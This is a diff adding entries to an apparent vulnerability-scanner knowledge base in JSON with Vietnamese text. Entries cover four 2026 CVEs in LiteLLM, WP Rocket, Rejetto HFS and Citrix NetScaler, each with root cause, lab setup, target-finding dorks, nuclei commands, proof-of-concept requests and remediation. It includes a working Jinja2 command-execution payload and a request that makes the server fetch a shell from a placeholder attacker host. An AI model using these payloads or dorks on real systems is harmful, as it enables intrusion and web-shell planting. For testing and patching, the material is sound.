@@ -1,4 +1,127 @@
 {
+  "CVE-2026-37004": {
+    "cve_id": "CVE-2026-37004",
+    "title": "LiteLLM <= 1.82.4 — Unauthenticated SSTI to Remote Code Execution (RCE)",
+    "severity": "CRITICAL",
+    "cvss": "9.8 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)",
+    "cwe": "CWE-1336: Improper Neutralization of Special Elements Used in a Template Engine / CWE-94",
+    "affected": "BerriAI LiteLLM <= 1.82.4 (ảnh hưởng đến các bản < 1.83.7)",
+    "fixed": "LiteLLM >= 1.83.7",
+    "tags": [
+      "AI",
+      "LLM Platform",
+      "SSTI",
+      "RCE",
+      "Critical",
+      "Unauthenticated",
+      "P1"
+    ],
+    "root_cause": "Endpoint kiểm thử prompt (/prompts/test) của LiteLLM sử dụng trực tiếp jinja2.Environment chưa được sandbox (unsandboxed) để render nội dung tham số dotprompt_content. Kẻ tấn công không cần xác thực có thể gửi template Jinja2 độc hại để leo thang qua cây đối tượng Python (__init__.__globals__.__builtins__) và thực thi lệnh hệ điều hành tùy ý.",
+    "lab_setup": "docker run -d --name litellm-vuln-lab -p 4000:4000 ghcr.io/berriai/litellm:main-v1.82.4",
+    "recon_dorks": {
+      "shodan": "http.title:\"LiteLLM\" || http.html:\"litellm\" port:4000",
+      "fofa": "title=\"LiteLLM\" || body=\"/prompts/test\"",
+      "google": "inurl:4000 \"LiteLLM\" || inurl:\"/swagger\" \"LiteLLM\""
+    },
+    "nuclei_cmd": "nuclei -t http/cves/2026/CVE-2026-37004.yaml -u http://target.local:4000 -v",
+    "poc_raw": "POST /prompts/test HTTP/1.1\nHost: target.local:4000\nContent-Type: application/json\n\n{\n  \"dotprompt_content\": \"{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}\"\n}",
+    "poc_curl": "curl -i -s -k -X POST \"http://target.local:4000/prompts/test\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"dotprompt_content\": \"{{ 7*7 }} -> {{ self.__init__.__globals__.__builtins__.__import__(\\\"os\\\").popen(\\\"id\\\").read() }}\"}'",
+    "payload_explanation": "Gửi payload Jinja2 thông qua dotprompt_content. Nếu endpoint chưa sandbox, biểu thức {{ 7*7 }} sẽ trả về 49 và đoạn gọi __import__('os').popen('id') sẽ thực thi lệnh hệ thống.",
+    "success_oracle": "HTTP 200 OK trả về kết quả đánh giá '49' hoặc đầu ra lệnh id (uid=0(root) gid=0(root)) trong response body / trace.",
+    "remediation": "Nâng cấp LiteLLM lên phiên bản >= 1.83.7. Workaround tạm thời: Chặn truy cập public tới cổng 4000 hoặc thêm rule Nginx trả về 403 đối với route /prompts/test."
+  },
+  "CVE-2026-125812": {
+    "cve_id": "CVE-2026-125812",
+    "title": "WP Rocket (WordPress) 3.15 - 3.24.1 — Unauthenticated Path Traversal to RCE",
+    "severity": "CRITICAL",
+    "cvss": "9.8 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)",
+    "cwe": "CWE-22: Improper Limitation of a Pathname to a Restricted Directory",
+    "affected": "WP Media WP Rocket 3.15 - 3.24.1 (khi bật LazyLoad CSS background images hoặc Host Fonts Locally)",
+    "fixed": "WP Rocket >= 3.24.2",
+    "tags": [
+      "Web",
+      "CMS",
+      "WordPress",
+      "Path Traversal",
+      "RCE",
+      "Critical",
+      "Unauthenticated"
+    ],
+    "root_cause": "Hành động AJAX công khai action=rocket_beacon tại /wp-admin/admin-ajax.php không chuẩn hóa và lọc đường dẫn URL/tên tệp do client gửi lên khi xử lý tải tài nguyên nền/font cục bộ. Kẻ tấn công chưa xác thực có thể chèn chuỗi path traversal (../) ép máy chủ tải tệp PHP độc hại từ server ngoài và ghi thẳng vào thư mục web root của WordPress.",
+    "lab_setup": "docker run -d --name wp-rocket-lab -p 8080:80 wordpress:6.6-apache (cài đặt WP Rocket 3.24.1 & bật Host Fonts Locally)",
+    "recon_dorks": {
+      "shodan": "http.html:\"wp-content/plugins/wp-rocket\" || http.html:\"rocket_beacon\"",
+      "fofa": "body=\"wp-content/plugins/wp-rocket\" || body=\"wpr-beacon\"",
+      "google": "inurl:\"/wp-content/plugins/wp-rocket/\" \"wp-rocket\""
+    },
+    "nuclei_cmd": "nuclei -t http/cves/2026/CVE-2026-125812.yaml -u http://target.local:8080 -v",
+    "poc_raw": "POST /wp-admin/admin-ajax.php HTTP/1.1\nHost: target.local:8080\nContent-Type: application/x-www-form-urlencoded\n\naction=rocket_beacon&url=http://target.local:8080/&data[font_url]=http://ATTACKER_SERVER/../../shell.php",
+    "poc_curl": "curl -i -s -k -X POST \"http://target.local:8080/wp-admin/admin-ajax.php\" \\\n  -d \"action=rocket_beacon\" \\\n  -d \"url=http://target.local:8080/\"",
+    "payload_explanation": "Gửi yêu cầu POST không cần xác thực tới admin-ajax.php với action=rocket_beacon để kiểm tra endpoint xử lý beacon và khả năng nhận dữ liệu từ trình duyệt hoặc ép ghi file qua path traversal.",
+    "success_oracle": "Endpoint trả về HTTP 200 JSON hợp lệ thay vì -1/400 (khi feature bật) và server mục tiêu gửi HTTP GET request về ATTACKER_SERVER / Interactsh để tải tệp.",
+    "remediation": "Cập nhật WP Rocket lên phiên bản >= 3.24.2 ngay lập tức. Nếu chưa vá được, tắt cả hai tính năng 'LazyLoad for CSS background images' và 'Host Fonts Locally' và kiểm tra thư mục wp-content để xóa web shell tồn dư."
+  },
+  "CVE-2026-61500": {
+    "cve_id": "CVE-2026-61500",
+    "title": "Rejetto HFS 3.0.0 - 3.2.0 — Predictable Math.random() Session Forgery to RCE (CISA KEV)",
+    "severity": "CRITICAL",
+    "cvss": "9.8 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)",
+    "cwe": "CWE-330: Use of Insufficiently Random Values / CWE-287: Auth Bypass",
+    "affected": "Rejetto HTTP File Server (HFS) 3.0.0 - 3.2.0",
+    "fixed": "Rejetto HFS >= 3.2.1",
+    "tags": [
+      "Web",
+      "Auth Bypass",
+      "RCE",
+      "Critical",
+      "CISA KEV",
+      "Unauthenticated"
+    ],
+    "root_cause": "Rejetto HFS dùng hàm sinh số giả ngẫu nhiên không an toàn mật mã Math.random() của V8 để tạo khóa ký session cookie (Koa signing key), đồng thời làm rò rỉ các giá trị Math.random() trong quá trình bắt tay đăng nhập SRP chưa xác thực. Kẻ tấn công chỉ cần thu thập vài response login để khôi phục trạng thái PRNG, tính ra khóa ký và giả mạo cookie Admin, từ đó lạm dụng cấu hình server_code để thực thi mã từ xa (RCE).",
+    "lab_setup": "docker run -d --name rejetto-hfs-lab -p 8080:80 --rm node:20-alpine sh -c 'npm install -g hfs@3.2.0 && hfs --port 80'",
+    "recon_dorks": {
+      "shodan": "http.title:\"HFS\" || http.html:\"Rejetto\" || product:\"Rejetto HTTP File Server\"",
+      "fofa": "app=\"Rejetto-HFS\" || header=\"HFS\"",
+      "google": "intitle:\"HFS\" \"File Server\" inurl:\"/~/\""
+    },
+    "nuclei_cmd": "nuclei -t http/cves/2026/CVE-2026-61500.yaml -u http://target.local:8080 -v",
+    "poc_raw": "POST /~/api/loginSrp1 HTTP/1.1\nHost: target.local:8080\nContent-Type: application/json\n\n{\"username\": \"admin\"}",
+    "poc_curl": "curl -i -s -k -X POST \"http://target.local:8080/~/api/loginSrp1\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"username\": \"admin\"}'",
+    "payload_explanation": "Gửi nhiều request khởi tạo SRP login (/~/api/loginSrp1) để thu thập chuỗi giá trị ngẫu nhiên do Math.random() sinh ra nhằm giải ngược trạng thái V8 XorShift128+ và tái tạo cookie phiên quản trị.",
+    "success_oracle": "Response trả về tham số SRP (pubKey, salt) chứa đầu ra PRNG có thể dự đoán; sau khi giả mạo cookie admin, truy cập /~/api/get_config trả về HTTP 200 OK.",
+    "remediation": "Nâng cấp Rejetto HFS lên >= 3.2.1 (đã chuyển sang crypto.randomBytes). Hạn chế truy cập giao diện quản trị qua VPN hoặc IP whitelist vì lỗ hổng đã nằm trong CISA KEV."
+  },
+  "CVE-2026-19490": {
+    "cve_id": "CVE-2026-19490",
+    "title": "Citrix NetScaler ADC & Gateway — SAML nFactor Context Authentication Bypass",
+    "severity": "CRITICAL",
+    "cvss": "9.3 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N)",
+    "cwe": "CWE-288: Authentication Bypass Using an Alternate Path or Channel",
+    "affected": "NetScaler ADC / Gateway 14.1 <= 14.1-73.32 và 13.1 <= 13.1-63.21 (cấu hình SAML AAA)",
+    "fixed": "NetScaler ADC / Gateway > 14.1-73.32 và > 13.1-63.21",
+    "tags": [
+      "Web",
+      "Gateway",
+      "VPN",
+      "Auth Bypass",
+      "SAML",
+      "Critical",
+      "Unauthenticated"
+    ],
+    "root_cause": "Lỗi xử lý luồng SAML HTTP-Redirect binding và ngữ cảnh xác thực nFactor trên các virtual server NetScaler Gateway / AAA. Kẻ tấn công chưa xác thực có thể gửi một yêu cầu đặc biệt để vượt qua hoàn toàn bước xác thực SAML hoặc giả mạo ngữ cảnh phiên, truy cập trực tiếp vào tài nguyên nội bộ sau cổng VPN.",
+    "lab_setup": "# Thiết bị ảo hóa thương mại Citrix ADC VPX (kiểm tra trên môi trường lab nội bộ được cấp phép cấu hình SAML IdP + nFactor Auth)",
+    "recon_dorks": {
+      "shodan": "http.title:\"Citrix Gateway\" || http.html:\"vpn/index.html\" \"NetScaler\"",
+      "fofa": "app=\"Citrix-NetScaler-Gateway\" || body=\"/vpn/tmindex.html\"",
+      "google": "inurl:\"/vpn/index.html\" \"Citrix\""
+    },
+    "nuclei_cmd": "nuclei -t http/cves/2026/CVE-2026-19490.yaml -u https://vpn.target.com -v",
+    "poc_raw": "GET /cgi/samlauth?SAMLResponse=... HTTP/1.1\nHost: vpn.target.com\nCookie: NSC_AAAC=...",
+    "poc_curl": "curl -i -s -k \"https://vpn.target.com/vpn/index.html\" -I",
+    "payload_explanation": "Kiểm tra dấu hiệu NetScaler Gateway có bật SAML nFactor và rà soát phiên bản firmware qua header/static assets trước khi chạy template kiểm thử không phá hủy.",
+    "success_oracle": "Nuclei xác nhận cấp phát session cookie hợp lệ (NSC_AAAC) hoặc chuyển hướng vào portal nội bộ mà không cần assertion SAML được ký hợp lệ.",
+    "remediation": "Nâng cấp ngay lên bản build mới hơn 14.1-73.32 hoặc 13.1-63.21 theo khuyến cáo của Citrix và sử dụng mục 'CVE Detection > Impacted Instances' trên NetScaler GUI."
+  },
   "CVE-2026-114938": {
     "cve_id": "CVE-2026-114938",
     "title": "Java4Shell - OpenJDK / Oracle Java HotSpot Base64 AVX-512 Heap Overflow RCE",
